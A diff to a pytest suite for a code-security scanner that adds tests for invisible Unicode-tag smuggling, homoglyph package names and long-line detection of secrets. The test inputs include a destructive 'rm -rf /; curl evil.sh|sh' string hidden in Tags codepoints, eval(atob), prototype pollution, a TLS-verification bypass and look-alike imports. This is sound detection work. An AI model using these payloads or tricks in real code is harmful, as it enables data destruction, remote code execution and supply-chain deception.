@@ -3,6 +3,7 @@ import os
 from unittest.mock import patch
 
 import pytest
+from _timing import assert_cpu_below
 
 from gitgalaxy.security.security_lens import SecurityLens
 
@@ -400,6 +401,73 @@ def test_unicode_steganography_ignores_single_emoji_presentation_selector(lens):
     assert counts.get("unicode_steganography", 0) == 0, "Hallucinated steganography on ordinary emoji text!"
 
 
+# Emoji subdivision flags (#4135): U+1F3F4 WAVING BLACK FLAG + a CLDR subdivision id
+# spelled in Unicode TAG codepoints + U+E007F CANCEL TAG.
+_BLACK_FLAG = "\U0001f3f4"
+_CANCEL_TAG = "\U000e007f"
+
+
+def _tags(text):
+    """Spell ASCII text in Unicode Tags-block codepoints (U+E0000 + codepoint)."""
+    return "".join(chr(0xE0000 + ord(ch)) for ch in text)
+
+
+def _flag(subdivision_id):
+    return _BLACK_FLAG + _tags(subdivision_id) + _CANCEL_TAG
+
+
+@pytest.mark.parametrize("subdivision_id", ["gbeng", "gbsct", "gbwls"])
+def test_unicode_steganography_ignores_subdivision_flag_tag_sequences(lens, subdivision_id):
+    """
+    [FALSE POSITIVE DEFENSE] (#4135) The England/Scotland/Wales flags are a run of
+    six Tags-block codepoints, but a well-formed emoji tag sequence -- U+1F3F4, then
+    3-7 lowercase-letter/digit tags, then U+E007F -- is benign text (V8, flutter,
+    excalidraw and symfony all carry them in tests and emoji tables).
+    """
+    flag = _flag(subdivision_id)
+    content = f'const flag = "{flag}";\nconst both = ["{flag}", "{flag}️"];\nlabel = "{flag}{_flag("usca")}"\n'
+
+    counts = lens.scan_content(content)["counts"]
+
+    assert counts.get("unicode_steganography", 0) == 0, f"Flag {subdivision_id!r} flagged as smuggling"
+
+
+@pytest.mark.parametrize(
+    "payload",
+    [
+        pytest.param(_tags("gbeng") + _CANCEL_TAG, id="tags-without-flag-base"),
+        pytest.param("x" + _tags("gbeng") + _CANCEL_TAG, id="tags-after-ordinary-char"),
+        pytest.param(_BLACK_FLAG + _tags("gbeng"), id="flag-missing-cancel-tag"),
+        pytest.param(_BLACK_FLAG + _tags("GBENG") + _CANCEL_TAG, id="uppercase-tags"),
+        pytest.param(_BLACK_FLAG + _tags("gb-en") + _CANCEL_TAG, id="punctuation-tag"),
+        pytest.param(_BLACK_FLAG + _tags("gbengland") + _CANCEL_TAG, id="overlong-subdivision-id"),
+        pytest.param(_BLACK_FLAG + _tags("rm -rf /;curl evil.sh|sh") + _CANCEL_TAG, id="ascii-payload-in-flag"),
+        pytest.param(_flag("gbeng") + _tags("payload"), id="payload-trailing-flag"),
+        pytest.param(_flag("gbeng") + "️️️", id="selectors-trailing-flag"),
+        pytest.param(_flag("gbeng") + "\U000e0101\U000e0102\U000e0103", id="vs-supplement-trailing-flag"),
+        pytest.param(_BLACK_FLAG + "\U000e0101\U000e0102\U000e0103" + _CANCEL_TAG, id="vs-supplement-after-flag"),
+    ],
+)
+def test_unicode_steganography_still_fires_on_tag_smuggling(lens, payload):
+    """
+    [DETECTION] (#4135) The flag exemption is tight: Tags-block runs with no U+1F3F4
+    base, malformed or overlong ids, a missing CANCEL TAG, or extra invisible
+    codepoints riding after a real flag all still count as smuggling.
+    """
+    counts = lens.scan_content(f'const s = "{payload}";\n')["counts"]
+
+    assert counts.get("unicode_steganography", 0) == 1, "Tag-block smuggling slipped through the flag exemption"
+
+
+def test_unicode_steganography_counts_smuggling_next_to_a_benign_flag(lens):
+    """[DETECTION] (#4135) A benign flag on the same line does not mask a separate payload run."""
+    content = f'const s = "{_flag("gbsct")} hi {_tags("exfil")}";\n'
+
+    counts = lens.scan_content(content)["counts"]
+
+    assert counts.get("unicode_steganography", 0) == 1
+
+
 def test_self_propagation_detects_self_copy_and_self_overwrite(lens):
     """
     [DETECTION] A worm's defining mechanical trait is duplicating or overwriting
@@ -486,8 +554,6 @@ def test_self_propagation_redos_immunity(lens):
     adversarial inputs target each new branch's gap: the flag repeat, the
     normalization wrapper, and the read-then-write span.
     """
-    import time
-
     payloads = [
         "cp " + "-a " * 20000,
         "shutil.copy(" + "os.path.abspath(" * 5000,
@@ -495,9 +561,10 @@ def test_self_propagation_redos_immunity(lens):
         "Copy-Item " + " " * 100000,
     ]
     for payload in payloads:
-        start = time.perf_counter()
-        lens.scan_content(payload)
-        assert time.perf_counter() - start < 3.0, f"pathological backtracking on {payload[:30]!r}"
+        # CPU time, best of 3 (#4477): ms honest, backtracking is minutes
+        assert_cpu_below(
+            lambda payload=payload: lens.scan_content(payload), 3.0, what=f"backtracking on {payload[:30]!r}"
+        )
 
 
 def test_self_propagation_ignores_ordinary_path_resolution_and_self_reads(lens):
@@ -536,7 +603,7 @@ def test_dead_code_ignores_interpreter_shebang_lines(lens):
     [FALSE POSITIVE DEFENSE] `#!/bin/bash` (and other `#!`-prefixed interpreter
     directives) is not "commented-out executable logic" -- it's the line every
     real shell/Python/etc. script needs to actually run. GHAS alert #847 flagged
-    `scripts/update_golden_masters.sh`'s own shebang under this signature because
+    a repo shell script's own shebang under this signature (the script is gone) because
     the old pattern's bare `#` alternative didn't distinguish `#!` from a real
     `#`-comment. `(?!!)` excludes only that one shape.
     """
@@ -685,15 +752,15 @@ def test_db_hooks_requires_a_receiver_and_cannot_span_a_newline(lens):
 # CANNOT be soundly gated (a zero-width/char-class/operator-only arm): gating
 # them would silently undercount. Everything else must gate.
 UNGATEABLE_SIGNATURES = {
-    "reflection_metaprogramming",  # zero-width unicode char-class branch
+    "reflection_metaprogramming",  # `\w{15,}=` long-base64 assignment branch (the zero-width half moved out, #4987)
     "bitwise_ops",  # XOR/operator chains, no keyword literal
     "unicode_steganography",  # a pure variation-selector char-class run
 }
 
 
 def _safe_content(content):
-    """Mirror of scan_content's ReDoS-armored haystack construction."""
-    return "\n".join(line.strip() for line in content.splitlines() if len(line) < 250)
+    """The haystack scan_content builds: the lens's own armor, not a copy (#8434)."""
+    return SecurityLens._armor(content)[0]
 
 
 def _gate_rejects(gate, safe_content):
@@ -818,3 +885,234 @@ def test_hardcoded_secrets_knows_non_english_credential_names(lens, src):
 )
 def test_hardcoded_secrets_non_english_names_keep_the_shape_guards(lens, src):
     assert lens.scan_content(src)["counts"].get("hardcoded_secrets", 0) == 0, src
+
+
+# ==============================================================================
+# Homoglyphs are confusables, not scripts (#3885)
+# ==============================================================================
+# Escaped on purpose: the look-alikes are the point, and a reader must see which is which.
+@pytest.mark.parametrize(
+    "src",
+    [
+        "import r\u0435quests\n",  # Cyrillic small ie for the `e`
+        "from \u0430\u0440\u0440\u04cf\u0435 import x\n",  # `apple` spelled entirely in Cyrillic
+        "import \U0001d42b\U0001d41e\U0001d42a\U0001d42e\U0001d41e\U0001d42c\U0001d42d\U0001d42c\n",  # math bold
+        "const r = require('\u0430xios');\n",  # Cyrillic small a
+        "import \u03bfs\n",  # Greek small omicron for the `o`
+        "import a\u3164b\n",  # invisible Hangul filler
+    ],
+)
+def test_a_name_that_passes_for_latin_is_a_homoglyph(lens, src):
+    assert lens.scan_content(src)["counts"]["homoglyphs"] == 1
+
+
+@pytest.mark.parametrize(
+    "src",
+    [
+        "from \u0434\u0430\u043d\u043d\u044b\u0435 import \u0437\u0430\u0433\u0440\u0443\u0437\u0438\u0442\u044c\n",  # Russian
+        "import \u03b1\u03b2\u03b3\n",  # Greek
+        "from calc_\u03b1\u03b2\u03b3 import f\n",  # Latin + Greek, but the Greek looks like nothing Latin
+        "const m = require('./\u0436\u0437\u0438');\n",
+        "import os  # \u043a\u043e\u043c\u043c\u0435\u043d\u0442\u0430\u0440\u0438\u0439\n",  # a Russian comment
+        "use \u043c\u043e\u0434\u0443\u043b\u044c;\n",
+    ],
+)
+def test_a_name_in_another_script_is_not_a_threat(lens, src):
+    assert lens.scan_content(src)["counts"]["homoglyphs"] == 0
+
+
+def test_the_skeleton_is_uts39s():
+    from gitgalaxy.security.security_lens import is_confusable_token
+
+    assert is_confusable_token("r\u0435quests")
+    assert is_confusable_token("\uff52\uff45\uff51")  # full-width: NFKC reduces it to ASCII
+    assert not is_confusable_token("requests")  # ASCII is not a homoglyph of itself
+    assert not is_confusable_token(
+        "\u0437\u0430\u0433\u0440\u0443\u0437\u0438\u0442\u044c"
+    )  # has letters with no Latin twin
+
+
+# --- #8429: a credential on a line of 250+ characters is still read ---------------------------------
+_AWS = 'aws_access_key_id = "AKIAIOSFODNN7EXAMPLE"'
+
+
+def _pad_to(prefix: str, suffix: str, width: int) -> str:
+    return prefix + ("x" * (width - len(prefix) - len(suffix))) + suffix
+
+
+@pytest.mark.parametrize("width", [250, 300, 449, 1000])
+def test_a_secret_on_a_long_line_is_counted_8429(lens, width):
+    # at the start, in the middle (across a chunk join) and at the end of the line
+    for line in (
+        _pad_to(_AWS + "; // ", "", width),
+        _pad_to("var pad = '", "'; " + _AWS, width),
+        "a = 1; " + "y" * (width // 2 - 7) + _AWS + "; " + "z" * (width // 2),
+    ):
+        assert len(line) >= 250
+        result = lens.scan_content("let ok = 1;\n" + line + "\n")
+        assert result["counts"]["hardcoded_secrets"] == 1, line
+        assert result["positions"]["hardcoded_secrets"] == [2]
+        site = result["sites"]["hardcoded_secrets"][0]
+        assert site[0] == 2 and line[site[1] - 1 :].startswith(result["snippets"]["hardcoded_secrets"][0])
+
+
+def test_a_long_line_without_a_secret_is_not_flagged_8429(lens):
+    near_miss = 'aws_access_key_id = "short"; ' + "x" * 300  # value under the 16-character floor
+    assert lens.scan_content(near_miss + "\n")["counts"]["hardcoded_secrets"] == 0
+
+
+def test_a_long_line_secret_is_counted_once_across_the_chunk_overlap_8429(lens):
+    line = "q" * 105 + _AWS + "r" * 300  # the key sits inside the 80-character overlap of two pieces
+    assert lens.scan_content(line + "\n")["counts"]["hardcoded_secrets"] == 1
+
+
+def test_a_poison_long_line_stays_bounded_8429(lens):
+    poison = "password=" + '"' + "A" * 5000 + "!" + ("password=" * 600) + "\n"
+    assert_cpu_below(lambda: lens.scan_content(poison), 5, what="poisoned long line")
+
+
+# --- #8429 slice 2: every other one-line signature reads a long line too ---------------------------------
+_SHORT_BODY = "".join(f"x{i} = {i}\n" for i in range(40))  # keeps the long line under the 90% minified fallback
+_LONG_LINE_TRIGGERS = {
+    "high_risk_execution": "eval(atob(s))",
+    "state_mutation": "Object.prototype.polluted = 1",
+    "safety_bypasses": "NODE_TLS_REJECT_UNAUTHORIZED = 0",
+    "reflection_metaprogramming": "atob(s)",
+    "db_hooks": "cursor.execute(q)",
+    "self_propagation": "shutil.copy(__file__, d)",
+    "shadow_imports": 'import "payload.png"',
+    "bitwise_ops": "k = a ^ b ^ c",
+    "unicode_steganography": "︀︁︂︃",
+}
+_LONG_LINE_NEAR_MISSES = {
+    "high_risk_execution": "evaluate(s)",
+    "state_mutation": "Object.prototype.polluted",
+    "safety_bypasses": "NODE_TLS_REJECT_UNAUTHORIZED",
+    "reflection_metaprogramming": "atobx(s)",
+    "db_hooks": "cursor.close()",
+    "self_propagation": "shutil.copy(src, d)",
+    "shadow_imports": 'import "payload.js"',
+    "bitwise_ops": "k = a ^ b",
+    "unicode_steganography": "︀︁",
+}
+
+
+def _long(trigger: str, lead: int) -> str:
+    return "p = '" + "x" * lead + "'; " + trigger + "; " + "y" * 300
+
+
+@pytest.mark.parametrize("key", sorted(_LONG_LINE_TRIGGERS))
+@pytest.mark.parametrize("lead", [0, 120, 300])
+def test_a_signature_on_a_long_line_matches_its_short_line_count_8429(lens, key, lead):
+    trigger = _LONG_LINE_TRIGGERS[key]
+    short = lens.scan_content(_SHORT_BODY + trigger + "\n")["counts"][key]
+    assert short >= 1, "the trigger must fire on a short line"
+    line = _long(trigger, lead)
+    assert len(line) >= 250
+    result = lens.scan_content(_SHORT_BODY + line + "\n")
+    assert result["counts"][key] == short
+    assert result["positions"][key] == [41]
+
+
+@pytest.mark.parametrize("key", sorted(_LONG_LINE_NEAR_MISSES))
+def test_a_long_line_near_miss_is_not_flagged_8429(lens, key):
+    assert lens.scan_content(_SHORT_BODY + _LONG_LINE_NEAR_MISSES[key] + "\n")["counts"][key] == 0
+    assert lens.scan_content(_SHORT_BODY + _long(_LONG_LINE_NEAR_MISSES[key], 120) + "\n")["counts"][key] == 0
+
+
+def test_a_long_line_hit_is_counted_once_across_the_chunk_overlap_for_every_signal_8429(lens):
+    for key, trigger in _LONG_LINE_TRIGGERS.items():
+        line = "q" * 108 + "; " + trigger + "; " + "r" * 300  # straddles the start of the second piece
+        assert lens.scan_content(_SHORT_BODY + line + "\n")["counts"][key] == 1, key
+
+
+def test_a_long_line_hit_honours_the_language_scope_8429(lens):
+    line = _long("child_process.exec(c)", 120)
+    assert lens.scan_content(_SHORT_BODY + line + "\n")["counts"]["high_risk_execution"] == 1
+
+
+def test_dead_code_and_homoglyphs_stay_blind_on_long_lines_8429(lens):
+    # documented in docs/known_blind_spots.md; pinned so a change to it is deliberate
+    line = _long("// x = compute(y); z = 3", 120) + "ㅤㅤ"
+    counts = lens.scan_content(_SHORT_BODY + line + "\n")["counts"]
+    assert counts["dead_code"] == 0 and counts["homoglyphs"] == 0
+
+
+@pytest.mark.parametrize("key", ["high_risk_execution", "reflection_metaprogramming", "bitwise_ops", "state_mutation"])
+def test_a_poison_long_line_stays_bounded_for_each_signature_8429(lens, key):
+    poison = {
+        "high_risk_execution": "eval(" * 800,
+        "reflection_metaprogramming": "\\x41" * 2000 + "a" * 15 + "='" + "A" * 3000,
+        "bitwise_ops": "k = " + "a ^ b " * 1500,
+        "state_mutation": "a.prototype." * 1500,
+    }[key]
+    assert_cpu_below(lambda: lens.scan_content(poison + "\n"), 5, what=f"poisoned long line ({key})")
+
+
+# --- #8427: the hidden-text (invisible Unicode) half reads a long line too --------------------------------
+_HIDDEN_ON_A_LINE = {
+    "bidi": "// check ‮ ⁦ admin",
+    "zero_width": "a​​ = 1",
+    "zwj_without_virama": "ab‍c = 1",
+    "unpaired_interlinear": "s = '￹x'",
+}
+_LEGIT_ON_A_LINE = {
+    "zwj_after_virama": "s = 'क्‍ष'",
+    "paired_interlinear": "s = '￹a￺b￻'",
+}
+
+
+@pytest.mark.parametrize("name", sorted(_HIDDEN_ON_A_LINE) + sorted(_LEGIT_ON_A_LINE))
+@pytest.mark.parametrize("lead", [0, 113, 117, 300])  # 113 / 117 put the text across the 120-char piece edge
+def test_hidden_unicode_on_a_long_line_matches_its_short_line_count_8427(lens, name, lead):
+    text = {**_HIDDEN_ON_A_LINE, **_LEGIT_ON_A_LINE}[name]
+    short = lens.scan_content(_SHORT_BODY + text + "\n")["counts"]["reflection_metaprogramming"]
+    assert (short >= 1) == (name in _HIDDEN_ON_A_LINE)
+    line = "q" * lead + " " + text + " " + "y" * 300
+    result = lens.scan_content(_SHORT_BODY + line + "\n")
+    assert result["counts"]["reflection_metaprogramming"] == short
+    assert result["positions"].get("reflection_metaprogramming", []) == [41] * short
+
+
+def test_a_poison_long_line_of_hidden_marks_stays_bounded_8427(lens):
+    poison = "￹" + ("a" * 600 + "￺") * 200 + "\n"
+    assert_cpu_below(lambda: lens.scan_content(poison), 5, what="poisoned long line (hidden text)")
+
+
+# --- #8429 slice 3: a high-entropy string literal on a line of 250+ characters is measured -----------------
+def _entropic(n: int) -> str:
+    import base64
+    import hashlib
+
+    raw = b"".join(hashlib.sha256(str(i).encode()).digest() for i in range(n // 40 + 2))
+    return base64.b64encode(raw).decode()[:n]
+
+
+@pytest.mark.parametrize("literal_len", [96, 300, 700, 1000])
+def test_an_entropic_literal_on_a_long_line_is_counted_8429(lens, literal_len):
+    blob = _entropic(literal_len)
+    assert "'" not in blob and '"' not in blob
+    # short literal (control), then the same literal on a line that is 250+ chars
+    line = "var b = '" + blob + "'; " + "z" * 300
+    assert len(line) >= 250
+    result = lens.scan_content("let ok = 1;\n" + line + "\n")
+    assert result["counts"]["entropy"] == 1
+    assert result["positions"]["entropy"] == [2]
+    assert result["snippets"]["entropy"][0].startswith(blob[:60])
+
+
+def test_a_long_line_with_low_entropy_or_prose_literal_is_not_flagged_8429(lens):
+    low = "var b = '" + "a" * 400 + "'; " + "z" * 300  # one repeated character
+    prose = "var b = '" + ("the quick brown fox jumps " * 12) + "'; " + "z" * 300  # spaces: prose, not a payload
+    assert lens.scan_content(low + "\n")["counts"]["entropy"] == 0
+    assert lens.scan_content(prose + "\n")["counts"]["entropy"] == 0
+
+
+def test_a_long_line_entropy_is_off_on_generated_files_8429(lens):
+    line = "var b = '" + _entropic(300) + "';"
+    assert lens.scan_content("// @generated\n" + line + "\n")["counts"]["entropy"] == 0
+
+
+def test_a_poison_long_line_entropy_stays_bounded_8429(lens):
+    poison = ("'" + "a\"" * 40) * 4000 + "\n"
+    assert_cpu_below(lambda: lens.scan_content(poison), 5, what="quote-heavy long line")
